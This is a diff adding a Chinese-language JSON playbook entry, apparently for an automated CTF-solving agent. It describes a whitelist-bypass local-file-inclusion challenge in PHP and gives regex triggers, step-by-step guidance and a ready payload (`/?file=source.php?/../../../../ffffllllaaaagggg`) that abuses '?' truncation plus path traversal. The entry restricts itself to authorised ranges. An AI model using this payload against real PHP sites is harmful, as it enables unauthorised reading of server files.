@@ -1,0 +1,29 @@
+{
+  "id": "web-file-inclusion-whitelist-trim",
+  "title": "文件包含：白名单 + '?' 截断（mb_substr/mb_strpos）+ 路径穿越读 flag",
+  "category": "web-file-inclusion",
+  "tags": ["web", "lfi", "文件包含", "whitelist", "白名单", "source.php", "hint.php", "mb_substr", "mb_strpos", "include", "highlight_file", "路径穿越"],
+  "triggers": [
+    "whitelist\\s*=\\s*\\[",
+    "source.php",
+    "hint.php",
+    "mb_substr",
+    "mb_strpos",
+    "highlight_file\\(__FILE__\\)",
+    "\\$_REQUEST\\['file'\\]",
+    "flag.*ffffllllaaaagggg",
+    "flag not here"
+  ],
+  "skill": "file-inclusion",
+  "budget": 5,
+  "playbook": [
+    "源码出现 whitelist + `include $_REQUEST['file']` + `mb_substr($page,0,mb_strpos($page.'?','?'))` ⇒ 白名单+`?`截断绕过",
+    "先直接 `GET /hint.php`（或源码注释）拿 flag 文件名（如 'flag in ffffllllaaaagggg'）",
+    "关键 payload（端点用**根路径 /`?file=`**，不是 /source.php）：`GET /?file=source.php?/../../../../ffffllllaaaagggg` —— checkFile 在 '?' 处截断成 source.php 过白名单，include 走 '?' 后路径穿越读白名单外文件",
+    "flag 文件带扩展名时：`GET /?file=source.php?/../../../../ffffllllaaaagggg.php`；无扩展名就直接用它当路径",
+    "路径穿越层数按 web 根到 flag 文件深度调整（多试 ../../ 叠加），响应不再是模板即命中"
+  ],
+  "lesson": "白名单文件包含题：checkFile 用 '?' 截断 + urldecode 做双重白名单校验，但 include 用的是原始 $_REQUEST['file']。用 `白名单成员?/../../路径/flag文件` 让 checkFile 截断成白名单成员、include 走 '?' 后的路径穿越读到白名单外的文件。",
+  "applicability": "授权靶场中 include 受 whitelist 约束、用 mb_substr/mb_strpos 在 '?' 处截断的白名单 LFI。",
+  "status": "curated"
+}
